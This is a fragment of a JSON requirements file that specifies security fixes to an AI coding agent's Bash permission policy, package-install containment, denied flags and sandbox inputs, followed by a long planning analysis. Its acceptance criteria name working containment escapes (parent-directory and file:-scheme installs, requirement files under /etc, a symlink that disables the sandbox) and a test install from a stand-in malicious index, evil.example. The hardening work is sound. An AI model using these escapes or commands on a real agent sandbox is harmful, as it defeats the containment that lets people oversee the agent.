+        "[unit] (guard, passes today) Given bashApproval: \"raw\" and no other applicable refusal, the Bash policy check for each of popd, pushd +1, pushd -1, pushd -n, command -p cd a and command -- cd a returns allowed: true, preserving raw mode's fail-open handling of unmodelled directory changes."
+      ],
+      "tags": [
+        "security",
+        "bash",
+        "containment",
+        "cwd"
+      ],
+      "dependencies": [],
+      "status": "passed",
+      "passes": true,
+      "attempts": 0,
+      "escalations": [],
+      "routing": {
+        "complexity": "medium",
+        "testStrategy": "three-session-tdd",
+        "reasoning": "A bounded head resolver and one stacked switch case change two existing modules while the raw consumer already ignores non-resolved results; the scope is medium, with strict isolated TDD required for containment.",
+        "initialComplexity": "medium",
+        "modelTier": "balanced",
+        "initialModelTier": "balanced"
+      },
+      "contextFiles": [
+        "packages/nax-agent/src/tools/bash-cwd.ts",
+        "packages/nax-agent/src/tools/policy-bash.ts",
+        "packages/nax-agent/src/tools/policy-bash-raw.ts",
+        "packages/nax-agent/test/unit/tools/policy-bash.test.ts",
+        "packages/nax-agent/test/unit/tools/policy-bash-raw.test.ts"
+      ],
+      "expectedFiles": [
+        "packages/nax-agent/test/unit/tools/policy-bash-cwd-frames.test.ts"
+      ],
+      "suggestedCriteria": [
+        "cdTargetsFor returns kind: \"not-cd\" for command -V cd, without attempting to resolve cd as a directory.",
+        "Given an unconditional gated Bash grant and a/inner.txt, command cd a && cat inner.txt returns allowed: true.",
+        "Given an unconditional gated Bash grant and existing directories, a semicolon-separated wrapped cd retains both possible cwd frames and denies a later path that escapes from either frame."
+      ],
+      "workdir": "packages/nax-agent",
+      "workdirSource": "stated",
+      "priorErrors": [],
+      "priorFailures": [],
+      "storyPoints": 1,
+      "classifierDecision": {
+        "mode": "shadow",
+        "model": "openrouter/~typesafe/jev-latest",
+        "level": 1,
+        "complexity": "simple",
+        "rung": {
+          "tier": "fast",
+          "agent": "native"
+        },
+        "confidence": 0.82,
+        "answers": {
+          "difficulty": 2.15,
+          "config_or_rename": 0,
+          "new_subsystem": 0.88,
+          "security_critical": 0.98,
+          "novel_algorithm": 0.04,
+          "convention_heavy": 0.04
+        },
+        "settings": {
+          "thresholds": {
+            "level2At": 2.2,
+            "level3At": 2.9
+          },
+          "floorFlags": [
+            "novel_algorithm"
+          ],
+          "minConfidence": 0.5,
+          "fallbackLevel": 2,
+          "models": [
+            "openrouter/~typesafe/jev-latest",
+            "openai/gpt-6-luna"
+          ]
+        },
+        "usage": {
+          "inputTokens": 1499,
+          "outputTokens": 113,
+          "cacheReadTokens": 0,
+          "cacheWriteTokens": 0
+        },
+        "costUsd": 0.000062958,
+        "decidedAt": "2026-12-21T11:14:02.601Z"
+      },
+      "storyGitRef": "9ce9c4f826b2371b3c2a31f8c6641379b1c27063"
+    },
+    {
+      "id": "US-006",
+      "title": "Install commands containment-check `..`, specifier schemes and flag-attached values",
+      "description": "**Goal** — Fix M5 by extracting install path candidates from positional tokens, schemes and attached flag values before checking normalized execution containment.\n\n**Motivation** — `npm install ..`, `npm install file:../../x`, `pip install --requirement=/etc/x` and `pip install -r../x` escape the containment check.\n\n**Approach** — `findPositionalPathConflict` and `isPathShapedToken` (`src/tools/package-managers.ts:339`, `:290`, module-private). Target: each argv token yields a candidate value. A `--long=value` token yields `value`; a short flag with an attached value (`-r../x`) yields the part after the two-character flag; a token starting with `file:`, `link:`, `portal:` or `git+file:` yields the part after the scheme; any other non-flag token yields itself. A bare flag with no value yields nothing. Scheme prefixes are matched case-insensitively. A candidate is path-shaped when it is `.` or `..`, or matches today's rules. A candidate that starts with `~/` names the home directory and is refused as outside the root (`validateArgv` already refuses a whole token with that prefix); a bare `~` or `~1.2.3` is unchanged. The containment check runs on `path.resolve(resolvedCwd, candidate)`. The error names the original argv token, not the extracted candidate. The candidate extraction lives in a new leaf file `src/tools/package-spec-paths.ts` (`installPathCandidate(token: string): string | undefined`).\n\nIntegration: `normalizeExec` (`packages/nax-agent/src/tools/package-managers.ts`) returns `{ argv, cwd }` or `{ error }`; installPathCandidate is reached from normalizeExec and the normalization ACs enter there. Preserve manager-specific normalized cwd, existing directory/scoping/scripts refusals, no-scripts mechanisms, and resolveWithin as the containment seam. `base` is the existing package-managers.test.ts fixture (repo root `/repo`, package `packages/foo`), including packageName `@acme/foo` and allowScripts false.\n\n**Scope** — In: the new leaf, private candidate/path check changes and two new test files; package-managers.test.ts is 575 lines, so put normalizeExec cases in package-managers-positional-paths.test.ts. Out: deniedFlag/manager-word recognition belongs to US-007 and cwd tracking belongs to US-005. US-006 only: the `workspace:` protocol is not treated as a path; it is a version range (`workspace:*`, `workspace:^1.0`). US-006 only: a bare semver token starting with `~` (`~1.2.3`) is path-shaped today and stays so; only a candidate starting with `~/` is refused.\n\n**Interface**\n```typescript\ninstallPathCandidate(token: string): string | undefined\n```\nDo not change normalizeExec's interface or expose a new public package entry. Error paths must retain the exact original argv token.",
+      "acceptanceCriteria": [
+        "[unit] Given base with repoRoot /repo and package packages/foo, normalizeExec({ ...base, argv: [\"npm\", \"install\", \"..\"], target: \"repoRoot\" }) returns an error that names \"..\".",
+        "[unit] Given the same base, normalizeExec({ ...base, argv: [\"npm\", \"install\", \"file:../../x\"], target: \"package\" }) returns an error that names file:../../x.",
+        "[unit] Given the same base, normalizeExec({ ...base, argv: [\"yarn\", \"add\", \"link:../../../x\"], target: \"package\" }) returns an error.",
+        "[unit] Given the same base, normalizeExec({ ...base, argv: [\"pip\", \"install\", \"--requirement=/etc/x\"], target: \"package\" }) returns an error.",
+        "[unit] Given the same base, normalizeExec({ ...base, argv: [\"pip\", \"install\", \"-r../../../x.txt\"], target: \"package\" }) returns an error.",
+        "[unit] Given the same base, normalizeExec({ ...base, argv: [\"pip\", \"install\", \"--editable=../../../x\"], target: \"package\" }) returns an error.",
+        "[unit] Given the same base, normalizeExec({ ...base, argv: [\"npm\", \"install\", \"file:./vendor/x\"], target: \"package\" }) returns an argv and no error.",
+        "[unit] Given the same base, normalizeExec({ ...base, argv: [\"pip\", \"install\", \"-r./requirements.txt\"], target: \"package\" }) returns an argv and no error.",
+        "[unit] Given the same base, normalizeExec({ ...base, argv: [\"pnpm\", \"add\", \"workspace:*\"], target: \"package\" }) returns an argv and no error.",
+        "[unit] installPathCandidate(\"--requirement=/etc/x\") returns \"/etc/x\".",
+        "[unit] installPathCandidate(\"-r../x\") returns \"../x\".",
+        "[unit] installPathCandidate(\"git+file:///etc/x\") returns \"///etc/x\".",
+        "[unit] installPathCandidate(\"--save-dev\") returns undefined.",
+        "[unit] installPathCandidate(\"left-pad\") returns \"left-pad\".",
+        "[unit] Given the same base, normalizeExec({ ...base, argv: [\"npm\", \"install\", \"file:~/x\"], target: \"package\" }) returns an error that names file:~/x.",
+        "[unit] (guard, passes today) Given the same base, normalizeExec({ ...base, argv: [\"npm\", \"install\", \"--save-prefix=~\", \"left-pad\"], target: \"package\" }) returns an argv and no error.",
+        "[unit] installPathCandidate(\"FILE:../x\") returns \"../x\"."
+      ],
+      "tags": [
+        "security",
+        "install",
+        "containment",
+        "argv"
+      ],
+      "dependencies": [],
+      "status": "passed",
+      "passes": true,
+      "attempts": 0,
+      "escalations": [],
+      "routing": {
+        "complexity": "medium",
+        "testStrategy": "three-session-tdd",
+        "reasoning": "A leaf parser and existing normalization check use standard containment primitives but must preserve manager-specific cwd and specifier compatibility; security-critical install containment requires strict isolated TDD.",
+        "initialComplexity": "medium",
+        "modelTier": "balanced",
+        "initialModelTier": "balanced"
+      },
+      "contextFiles": [
+        "packages/nax-agent/src/tools/package-managers.ts",
+        "packages/nax-agent/test/unit/tools/package-managers.test.ts",
+        "packages/nax-agent/src/tools/package-managers-types.ts",
+        "packages/nax-agent/src/tools/exec-guard.ts",
+        "packages/nax-agent/src/tools/policy.ts"
+      ],
+      "expectedFiles": [
+        "packages/nax-agent/src/tools/package-spec-paths.ts",
+        "packages/nax-agent/test/unit/tools/package-spec-paths.test.ts",
+        "packages/nax-agent/test/unit/tools/package-managers-positional-paths.test.ts"
+      ],
+      "suggestedCriteria": [
+        "installPathCandidate(\"portal:../x\") returns \"../x\".",
+        "installPathCandidate(\"LiNk:./vendor/x\") returns \"./vendor/x\".",
+        "installPathCandidate(\"-r\") returns undefined.",
+        "Given base and argv [\"npm\", \"install\", \".\"], normalizeExec returns argv and cwd /repo without an error."
+      ],
+      "workdir": "packages/nax-agent",
+      "workdirSource": "stated",
+      "priorErrors": [],
+      "priorFailures": [],
+      "storyPoints": 1,
+      "classifierDecision": {
+        "mode": "shadow",
+        "model": "openrouter/~typesafe/jev-latest",
+        "level": 2,
+        "complexity": "medium",
+        "rung": {
+          "tier": "balanced",
+          "agent": "native"
+        },
+        "confidence": 0.67,
+        "answers": {
+          "difficulty": 2.31,
+          "config_or_rename": 0,
+          "new_subsystem": 0.99,
+          "security_critical": 0.99,
+          "novel_algorithm": 0.04,
+          "convention_heavy": 0.07
+        },
+        "settings": {
+          "thresholds": {
+            "level2At": 2.2,
+            "level3At": 2.9
+          },
+          "floorFlags": [
+            "novel_algorithm"
+          ],
+          "minConfidence": 0.5,
+          "fallbackLevel": 2,
+          "models": [
+            "openrouter/~typesafe/jev-latest",
+            "openai/gpt-6-luna"
+          ]
+        },
+        "usage": {
+          "inputTokens": 1316,
+          "outputTokens": 113,
+          "cacheReadTokens": 0,
+          "cacheWriteTokens": 0
+        },
+        "costUsd": 0.000055272,
+        "decidedAt": "2026-12-21T11:14:02.601Z"
+      },
+      "storyGitRef": "4ebe2614cb2bd90a7567666443e1f88d2358ea1d"
+    },
+    {
+      "id": "US-007",
+      "title": "`-i` and `-g` are refused only in package-manager commands",
+      "description": "**Goal** — Fix M6 by applying short installer flags -i and -g only when a package-manager word is present, consistently in gated Bash and RunCommand.\n\n**Motivation** — Gated Bash (`policy-bash.ts:223`, `refuseWords`) and RunCommand (`run-command-exec.ts:135`, `runExecBranch`) both refuse `grep -i`, `sed -i`, `ls -i`, `find . -iname x` and `rg -g x foo` with a non-escalatable deny, even under an unconditional grant.\n\n**Approach** — `deniedFlag(argv: readonly string[]): string | undefined` (`src/tools/exec-guard.ts:136`). Target: `deniedFlag(argv: readonly string[], opts?: { shortFlags?: boolean }): string | undefined`; with `shortFlags: false` the two-character entries of `DENIED_FLAGS` (`-i`, `-g`) are skipped and the long flags are still checked; the default is `true`. Both callers pass `shortFlags: hasManagerWord(words)`. `hasManagerWord(words: readonly string[]): boolean` is a new leaf export in `src/tools/manager-words.ts`: true when any word, after taking its basename, lower-casing it and stripping a `.cmd`, `.exe`, `.ps1` or `.bat` suffix and then a trailing version suffix matching `\\d+(\\.\\d+)*` (so `pip3` and `pip3.12` become `pip`), is one of bun, npm, pnpm, yarn, pip, uv, go, cargo (the keys of `MANAGER_TABLE`) or one of the launcher aliases `pipx`, `yarnpkg`, `uvx`. The leaf must not import `package-managers.ts` or `policy.ts` (the import-cycle baseline is 0), so it holds its own copy of the name list with a comment pointing at `MANAGER_TABLE`; a drift-guard test (US-007) checks every `MANAGER_TABLE` key against it.\n\nIntegration: hasManagerWord is reached from gated Bash through `compileToolPolicy(...).check(\"Bash\", ...)` and from RunCommand through `runExecBranch`; policy and runExecBranch ACs enter there. In the Bash ACs the policy is `compileToolPolicy([{ tool: \"Bash\", patterns: [\"*\"] }], root)` in its default `gated` mode. Keep long flag denial and default direct deniedFlag behavior unchanged. Invoke Bash policy checks through check(\"Bash\", { pathFields: [], commandField: \"command\" }, { command }). In runExecBranch use its argv as the words supplied to hasManagerWord. Its fixture must supply opts.exec with repoRoot, packageWorkdir, allowScripts and a launcher whose stub returns exitCode: 0, timedOut: false and output; observe request.spec.argv after narrowing request.spec.kind to \"argv\", before any shell wrapping (LaunchRequest has no top-level argv). Do not mistake runExecBranch for the runtime's policy/grant matcher.\n\n**Scope** — In: exec-guard.ts, refuseWords, runExecBranch, new manager-words.ts, direct option checks and the three named new satellite test files. Copy the ctx() helper and launcher stub from run-command-exec-sandbox.test.ts (they are file-local); stub launches rather than running real commands. Out: cwd tracking in policy-bash.ts belongs to US-005, install path extraction belongs to US-006, and sandbox inputs belong to US-008. US-007 only: `grep -i npm file.txt`, `grep -i go file.txt` and `grep -i uv file.txt` are still refused, because a package-manager word appears in the command.\n\n**Interface**\n```typescript\ndeniedFlag(argv: readonly string[], opts?: { shortFlags?: boolean }): string | undefined\nhasManagerWord(words: readonly string[]): boolean\n```\nDo not import the manager knowledge table into the new leaf; only the drift-guard test needs to compare against it.",
+      "acceptanceCriteria": [
+        "[unit] Given the default gated unconditional Bash policy, the Bash check for grep -i foo file.txt returns allowed: true.",
+        "[unit] Given the same policy, the Bash check for sed -i s/a/b/ file.txt returns allowed: true.",
+        "[unit] Given the same policy, the Bash check for find . -iname x returns allowed: true.",
+        "[unit] Given the same policy, the Bash check for rg -g x foo returns allowed: true.",
+        "[unit] Given the same policy, the Bash check for npm i -g left-pad returns allowed: false with a reason that includes flag -g is not permitted.",
+        "[unit] Given the same policy, the Bash check for env npm i -g left-pad returns allowed: false with a reason that includes flag -g is not permitted.",
+        "[unit] Given the same policy, the Bash check for curl --proxy http://p http://x returns allowed: false with a reason that includes flag --proxy is not permitted.",
+        "[unit] runExecBranch with an exec context and a successful launcher stub, for RunCommand argv [\"grep\", \"-i\", \"foo\", \"file.txt\"], returns isError: false and the launcher stub receives request.spec with kind: \"argv\" and argv [\"grep\", \"-i\", \"foo\", \"file.txt\"].",
+        "[unit] runExecBranch for RunCommand argv [\"npm\", \"i\", \"-g\", \"left-pad\"] returns isError: true with content flag -g is not permitted.",
+        "[unit] deniedFlag([\"grep\", \"-i\"], { shortFlags: false }) returns undefined.",
+        "[unit] deniedFlag([\"grep\", \"--registry=x\"], { shortFlags: false }) returns \"--registry\".",
+        "[unit] deniedFlag([\"pip\", \"-ihttps://index\"]) returns \"-i\".",
+        "[unit] hasManagerWord([\"env\", \"npm\", \"i\"]) returns true.",
+        "[unit] hasManagerWord([\"/usr/local/bin/NPM.cmd\", \"i\"]) returns true.",
+        "[unit] hasManagerWord([\"grep\", \"-i\", \"foo\"]) returns false.",
+        "[unit] hasManagerWord([\"pip3.12\", \"install\"]) returns true.",
+        "[unit] (guard, passes today) Given the same default gated Bash policy, the Bash check for pip3 install -i https://evil.example/simple x returns allowed: false with a reason that includes flag -i is not permitted.",
+        "[unit] For every key k of MANAGER_TABLE, hasManagerWord([k]) returns true.",
+        "[unit] hasManagerWord([\"yarnpkg\", \"add\"]), hasManagerWord([\"pipx\", \"install\"]) and hasManagerWord([\"uvx\", \"x\"]) each return true."
+      ],
+      "tags": [
+        "security",
+        "bash",
+        "exec",
+        "package-managers"
+      ],
+      "dependencies": [],
+      "status": "passed",
+      "passes": true,
+      "attempts": 0,
+      "escalations": [],
+      "routing": {
+        "complexity": "medium",
+        "testStrategy": "three-session-tdd",
+        "reasoning": "A leaf normalizer and optional flag control must be wired to both execution paths without creating import cycles or weakening long-flag protection; security-critical screening requires strict isolated TDD.",
+        "initialComplexity": "medium",
+        "modelTier": "balanced",
+        "initialModelTier": "balanced"
+      },
+      "contextFiles": [
+        "packages/nax-agent/src/tools/exec-guard.ts",
+        "packages/nax-agent/src/tools/policy-bash.ts",
+        "packages/nax-agent/src/tools/run-command-exec.ts",
+        "packages/nax-agent/src/tools/package-managers-table.ts",
+        "packages/nax-agent/test/unit/tools/run-command-exec-sandbox.test.ts"
+      ],
+      "expectedFiles": [
+        "packages/nax-agent/src/tools/manager-words.ts",
+        "packages/nax-agent/test/unit/tools/manager-words.test.ts",
+        "packages/nax-agent/test/unit/tools/policy-bash-flags.test.ts",
+        "packages/nax-agent/test/unit/tools/run-command-exec-flags.test.ts"
+      ],
+      "suggestedCriteria": [
+        "Given the default gated unconditional Bash policy, the Bash check for ls -i returns allowed: true.",
+        "deniedFlag([\"npm\", \"-g\"], { shortFlags: true }) returns \"-g\".",
+        "hasManagerWord([\"/opt/bin/PIP3.12.EXE\", \"install\"]) returns true.",
+        "hasManagerWord([\"/opt/bin/npm.ps1\"]) and hasManagerWord([\"/opt/bin/npm.bat\"]) each return true.",
+        "runExecBranch with argv [\"curl\", \"--proxy\", \"http://p\", \"http://x\"] returns isError: true with content flag --proxy is not permitted, without invoking the launcher."
+      ],
+      "workdir": "packages/nax-agent",
+      "workdirSource": "stated",
+      "priorErrors": [],
+      "priorFailures": [],
+      "storyPoints": 1,
+      "classifierDecision": {
+        "mode": "shadow",
+        "model": "openrouter/~typesafe/jev-latest",
+        "level": 1,
+        "complexity": "simple",
+        "rung": {
+          "tier": "fast",
+          "agent": "native"
+        },
+        "confidence": 0.91,
+        "answers": {
+          "difficulty": 2.09,
+          "config_or_rename": 0,
+          "new_subsystem": 0.99,
+          "security_critical": 0.99,
+          "novel_algorithm": 0.03,
+          "convention_heavy": 0.06
+        },
+        "settings": {
+          "thresholds": {
+            "level2At": 2.2,
+            "level3At": 2.9
+          },
+          "floorFlags": [
+            "novel_algorithm"
+          ],
+          "minConfidence": 0.5,
+          "fallbackLevel": 2,
+          "models": [
+            "openrouter/~typesafe/jev-latest",
+            "openai/gpt-6-luna"
+          ]
+        },
+        "usage": {
+          "inputTokens": 1547,
+          "outputTokens": 113,
+          "cacheReadTokens": 0,
+          "cacheWriteTokens": 0
+        },
+        "costUsd": 0.000064974,
+        "decidedAt": "2026-12-21T11:14:02.601Z"
+      },
+      "storyGitRef": "73671135e826b25828e2b5e0d4201935adbf45be"
+    },
+    {
+      "id": "US-008",
+      "title": "A `.nax/` symlink to a glob-named path does not disable the sandbox",
+      "description": "**Goal** — Fix M7 by omitting unrepresentable resolved discovered paths from sandbox inputs through one shared literal-path predicate.\n\n**Motivation** — A symlink `.nax/zz -> /tmp/a*b` passes, `literal()` in `policy-builder.ts:94-103` then throws `SANDBOX_POLICY_NOT_LITERAL` on the resolved path, and every following sandboxed command fails until the link is removed by hand.\n\n**Approach** — `listNaxEntries(root, stateDir)` (`src/sandbox/policy-inputs.ts:65`) and `nestedDenyPaths(root, matches)` (`nested-mandatory-denies.ts:81`). Target: both drop an entry whose realpath (`realOrRaw`) contains a `SANDBOX_GLOB_CHARS` character, in addition to the name test. The rule has one definition: a new leaf `src/sandbox/literal-path.ts` exports `isLiteralPath(p: string): boolean` (`!SANDBOX_GLOB_CHARS.test(realOrRaw(p))`), and `git-guards.ts`'s private `isLiteral` is replaced by it. A dropped `.nax/` entry gets no `projectStateDenies` deny (`policy-builder.ts:162-169`); its resolved path is a glob path the OS sandbox cannot deny literally anyway. `nestedDenyPaths` covers only paths strictly below the root; the root-level mandatory entries are out of scope.\n\nIntegration: `isLiteralPath` is reached from listNaxEntries and nestedDenyPaths; the ACs enter there, not only through the new leaf. `buildSandboxPolicy(input: SandboxPolicyInput): SandboxPolicy` (`packages/nax-agent/src/sandbox/policy-builder.ts:171`); its `literal()` helper stays the fail-closed backstop and keeps throwing `SANDBOX_POLICY_NOT_LITERAL`. Reuse realOrRaw from #src/internal/realpath, which resolves dangling-link targets too, and SANDBOX_GLOB_CHARS from config/schemas-sandbox.ts. Feed discovered .nax names through SandboxPolicyInput.naxEntries with projectStateDir: \".nax\", and feed the nestedDenyPaths result through SandboxPolicyInput.nestedMandatoryDenies; assert the returned policy's denyWrite. In the poisoned-entry fixture use the arbitrary name zz, which is not in ownedPaths.deniedEntries: projectStateDenies separately retains those fixed host-owned entries, so filtering discovery is not a request to remove fixed denies. Preserve current literal-name filtering, nested mapping/root boundaries and git guard behavior while sharing the resolved-path predicate.\n\n**Scope** — In: the new leaf, both discovered-input filters, replacement of git-guards' duplicate predicate, new literal-path.test.ts and relevant existing sandbox unit cases. Out: scratchpad confinement is US-004; cwd and argv policy fixes are US-005–US-007. US-008 only: a root-level mandatory-deny entry (`.claude/settings*.json`, `.mcp.json`, `.vscode`, `.idea`, a queue-control file) that is itself a symlink to a glob-named path still makes `literal()` throw; a later feature handles it. Do not catch or suppress literal() errors generally, remove symlinks, add glob support, or turn off the OS sandbox.\n\n**Interface**\n```typescript\nisLiteralPath(p: string): boolean\nbuildSandboxPolicy(input: SandboxPolicyInput): SandboxPolicy\n```\nThe builder interface is unchanged. Both existing and missing glob-named symlink targets must be filtered before the builder is given discovered denies.",
+      "acceptanceCriteria": [
+        "[unit] With <root>/.nax/zz a symlink to the missing path <outside>/a*b and <root>/.nax/features a directory, listNaxEntries(root, \".nax\") returns a list that includes \"features\" and omits \"zz\".",
+        "[unit] With <root>/.nax/ok a symlink to the existing directory <outside>/plain, listNaxEntries(root, \".nax\") returns a list that includes \"ok\".",
+        "[unit] With <root>/pkg/.mcp.json a symlink to <outside>/c*d, nestedDenyPaths(root, [\"pkg/.mcp.json\"]) returns an empty list.",
+        "[unit] With <root>/pkg/.mcp.json a real file, nestedDenyPaths(root, [\"pkg/.mcp.json\"]) returns [<root>/pkg/.mcp.json].",
+        "[unit] buildSandboxPolicy, given as its nax entries the result of listNaxEntries for a root whose .nax/zz is a symlink to <outside>/a*b, returns a policy and does not throw.",
+        "[unit] (guard, passes today) buildSandboxPolicy given a write root that contains * still throws a NaxError with code SANDBOX_POLICY_NOT_LITERAL.",
+        "[unit] isLiteralPath returns false for a symlink whose target path contains *, true for a plain directory path, and false for the string /tmp/a*b.",
+        "[unit] Given .nax/zz -> <outside>/a*b and an ownedPaths policy whose deniedEntries does not contain zz, buildSandboxPolicy with projectStateDir: \".nax\" and naxEntries from listNaxEntries returns denyWrite containing neither <root>/.nax/zz nor <outside>/a*b, without throwing for that entry.",
+        "[unit] Given <root>/pkg/.mcp.json -> <outside>/c*d strictly below the root, buildSandboxPolicy with nestedMandatoryDenies set to nestedDenyPaths(root, [\"pkg/.mcp.json\"]) returns denyWrite containing neither <root>/pkg/.mcp.json nor <outside>/c*d, without throwing for that path."
+      ],
+      "tags": [
+        "security",
+        "sandbox",
+        "symlinks",
+        "availability"
+      ],
+      "dependencies": [],
+      "status": "passed",
+      "passes": true,
+      "attempts": 0,
+      "escalations": [],
+      "routing": {
+        "complexity": "medium",
+        "testStrategy": "three-session-tdd",
+        "reasoning": "One shared realpath predicate is wired into three existing modules while preserving the builder's fail-closed backstop and nested scope; sandbox policy changes require strict isolated TDD.",
+        "initialComplexity": "medium",
+        "modelTier": "balanced",
+        "initialModelTier": "balanced"
+      },
+      "contextFiles": [
+        "packages/nax-agent/src/sandbox/policy-inputs.ts",
+        "packages/nax-agent/src/sandbox/nested-mandatory-denies.ts",
+        "packages/nax-agent/src/sandbox/git-guards.ts",
+        "packages/nax-agent/src/sandbox/policy-builder.ts",
+        "packages/nax-agent/test/unit/sandbox/policy-inputs.test.ts"
+      ],
+      "expectedFiles": [
+        "packages/nax-agent/src/sandbox/literal-path.ts",
+        "packages/nax-agent/test/unit/sandbox/literal-path.test.ts"
+      ],
+      "suggestedCriteria": [
+        "isLiteralPath returns false for resolved paths containing ?, [, ], { or }, as it does for *.",
+        "listNaxEntries continues omitting a glob-character entry name even when that name is a symlink to a plain resolved target.",
+        "listGitGuardFiles continues omitting a guard file whose symlink target contains a glob character after the predicate is shared."
+      ],
+      "workdir": "packages/nax-agent",
+      "workdirSource": "stated",
+      "priorErrors": [],
+      "priorFailures": [],
+      "storyPoints": 1,
+      "classifierDecision": {
+        "mode": "shadow",
+        "model": "openrouter/~typesafe/jev-latest",
+        "level": 1,
+        "complexity": "simple",
+        "rung": {
+          "tier": "fast",
+          "agent": "native"
+        },
+        "confidence": 0.86,
+        "answers": {
+          "difficulty": 2.12,
+          "config_or_rename": 0.01,
+          "new_subsystem": 0.99,
+          "security_critical": 1,
+          "novel_algorithm": 0.03,
+          "convention_heavy": 0.06
+        },
+        "settings": {
+          "thresholds": {
+            "level2At": 2.2,
+            "level3At": 2.9
+          },
+          "floorFlags": [
+            "novel_algorithm"
+          ],
+          "minConfidence": 0.5,
+          "fallbackLevel": 2,
+          "models": [
+            "openrouter/~typesafe/jev-latest",
+            "openai/gpt-6-luna"
+          ]
+        },
+        "usage": {
+          "inputTokens": 1444,
+          "outputTokens": 113,
+          "cacheReadTokens": 0,
+          "cacheWriteTokens": 0
+        },
+        "costUsd": 0.000060648,
+        "decidedAt": "2026-12-21T11:14:02.601Z"
+      },
+      "storyGitRef": "dd15a14e7b4c22fd77f9d59eb0e4fa98242d2692"
+    }
+  ],
+  "analysis": "Goal and completion: address review findings M1-M7 with the eight binding stories, preserving their workdirs and the sole dependency US-002 -> US-001. This is an existing-code security-hardening bundle, not a redesign of permissions or sandboxing. Completion means the specified behavioral changes are reached through production entry points, the negative cases leave no effects, and the stated compatibility guards remain intact. No application implementation changes are made by this PRD-writing task.\n\nDiscovery and conventions: graph-navigation tools were unavailable, so exploration used repository-rooted direct reads and text searches. Both affected packages are strict TypeScript ESM libraries with Node-compatible shipped source, Bun unit tests and Node/vitest contracts; see packages/nax-agent/package.json:9-24 and packages/nax-agent-acp/package.json:9-20. Their scripts define package-scoped test, build, check:all, API and coverage commands (packages/nax-agent/package.json:25-48; packages/nax-agent-acp/package.json:21-42). Use #src/ and #test/ aliases internally, explicit .ts extensions for relative source imports, Node builtins rather than Bun in shipped code, the runtime spawn slot, and existing _deps seams rather than patched globals. ACP imports nax-agent only through @nathapp/nax-agent's public entry. New leaf exports here are module-local implementation surfaces, not instructions to expand src/index.ts or the public API snapshot. No dependency additions, release/version bumps or persistence migrations are needed. All eight stories concern access-control or sandbox boundaries and therefore use three-session-tdd even when their implementation is small. Regressions must be demonstrated against old behavior; keep test-writing isolated from src changes, including when a new helper does not yet exist. Run targeted bun test paths from each story's workdir, never bare bun test; normal package gates remain pipeline tasks rather than ACs.\n\nUS-001 / US-002, M1: packages/nax-agent/src/permissions/approval-memory.ts:68-99 validates execute tools, masks, plain first/second words and wrappers, preserves special npm/pnpm/yarn refusals, then currently returns only the first two words for other commands. The package-manager branch at :85-96 already computes the required full plain-word suffix. Move/share that final key construction without altering existing undefined returns or the single-word return. Update the docblock at :63-67. approvalMemoryApplies at :107-110 is separate and unchanged: allows refuse shell metacharacters or non-plain/flag suffixes; denies apply only after a matching key has been found. The unit table at packages/nax-agent/test/unit/permissions/approval-memory.test.ts:10-44 contains the stale whitespace expectation at :12, and :82-170 guards applicability, package aliases, flags and exclusions. Public re-exports already exist at packages/nax-agent/src/permissions/index.ts:6 and src/index.ts:249. Production consumers are the ACP broker (packages/nax-agent-acp/src/server/permissions.ts:122-127) and chat ask controller (packages/nax/src/chat/ask-controller.ts:308-311, :345-346). The former looks up a caller-supplied per-session Map and stores remembered decisions at :115; the latter holds a Set at :164. Keys are not persisted, so no on-disk invalidation or compatibility shim is appropriate. Differing plain arguments now re-ask, including remembered denials; flags still prevent allow reuse even when filtered out of a key. US-002 is intentionally the binding test-only compatibility story: reuse setup(), approval(), select(), drain(), asks and answers in packages/nax-agent-acp/test/unit/server/permissions.test.ts:27-55. Four stale cases are at :96, :180, :207 and :235. Do not fork approvalMemoryKey inside the broker.\n\nSpec conflict explicitly identified: the US-002 Modifies prose says the reject half of the compound-command fixture stays unchanged, but that fixture at packages/nax-agent-acp/test/unit/server/permissions.test.ts:222-227 remembers git push and then submits git push && echo done. The mandated words.slice(1).filter(PLAIN_WORD/non-flag) algorithm produces Bash:git push versus Bash:git push echo done. Keeping one ask would require changing the exact-key algorithm or adding fallback lookup, neither specified by the ACs. The operator was asked and replied only 'continue'. This PRD follows the explicit full-argv algorithm and authoritative ACs; it does not direct a prefix fallback or a change to approvalMemoryApplies. Preserve remembered-reject applicability when the lookup key actually matches, but flag the stale unchanged-fixture claim for verifier/maintainer review rather than weakening exact-key memory. Other US-002 replacement invariants are retained explicitly.\n\nUS-003, M2: packages/nax-agent/src/tools/runtime.ts:230-231 initializes advertisedNames as an empty set; advertised() at :330-340 intersects declared tools, grants and registered tools, storing returned names. callTool at :342 checks registration, derives policy identity at :350 and calls opts.policy.check at :403, but does not enforce that intersection. The helper belongs in packages/nax-agent/src/tools/runtime-calltool.ts, whose PolicyVerdict alias is at :38 and resolveDenialOutcome at :520-563 already preserves denial logging and advertised redirects. Apply the ceiling to the policy result before ask resolution, shadow/guard handling and execution. A true final denial must remain unchanged; allowed:false,outcome:ask is not a final denial and must be converted when the name is unavailable. The registered call name is distinct from policy identity: resolvePolicyIdentity at :140-146 maps RunCommand argv to Exec, which is a marker, not a registered tool (packages/nax-agent/src/tools/types.ts:10-15). Use name for the ceiling and ?? new Set() only when supplying redirect names. No advertised() call retains existing behavior; advertised([]) must not be conflated with that state. The sole production runtime construction is packages/nax-agent/src/coding-tools/coding-tool-support.ts:264, followed by runtime.advertised at :331. Its support returns runtime at :348-350, so test that path as well as the factory. Copy patterns from packages/nax-agent/test/unit/tools/runtime.test.ts:20-44 and test/unit/coding-tools/coding-tool-support.test.ts:15-25. runtime.ts is 587 lines and runtime-calltool.ts is 563; avoid broad growth/refactoring. runtime.test.ts is 760 lines: add no cases there; author the two named satellite tests. Preserve unknown-tool refusals, existing policy denials/redirects, asks for available tools and audit behavior.\n\nUS-004, M3: packages/nax-agent/src/tools/policy-paths-branch.ts:367-405 computes effectiveRoot using realOrRaw(join(resolvedRoot, confineTo)), verifies only root containment and then anchors every path-bearing field to it. Insert the redirected-directory comparison after the existing outside-root guard, using ctx.deny(reason, true); compileToolPolicy's deny defaults breach to false (packages/nax-agent/src/tools/policy.ts:147-149), so the explicit true is important. The policy root is already canonicalized at policy.ts:104. packages/nax-agent/src/internal/realpath.ts:94-104 follows existing and dangling symlinks component-by-component and preserves missing suffixes; it should be reused, not changed. Compare against a join of that canonical root, not a raw /tmp spelling, to avoid macOS /tmp -> /private/tmp false refusals. ScratchpadWrite and ScratchpadRead declare confineTo at packages/nax-agent/src/tools/scratchpad.ts:51 and :106 and consume resolvedPaths, so the shared branch covers both without touching tool bodies or nax-owned-writes. 